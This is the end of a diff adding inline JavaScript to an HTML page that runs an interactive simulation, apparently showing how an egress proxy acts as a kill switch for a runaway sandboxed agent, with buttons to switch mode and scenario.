+          ].join("\n");
+          simVerdict.className = "sim-verdict verdict-danger";
+          verdictTitle.textContent = "No Kill Switch — Agent Keeps Running";
+          verdictDesc.textContent = "Without an egress proxy, you must rotate every individual key to stop a runaway sandbox.";
+        }
+      }
+
+      for (const btn of modeButtons) {
+        btn.addEventListener("click", () => {
+          mode = btn.dataset.mode;
+          renderSimulation();
+        });
+      }
+
+      for (const btn of scenarioButtons) {
+        btn.addEventListener("click", () => {
+          scenario = btn.dataset.scenario;
+          renderSimulation();
+        });
+      }
+
+      renderSimulation();
+    })();
+  </script>
+</body>
+</html>
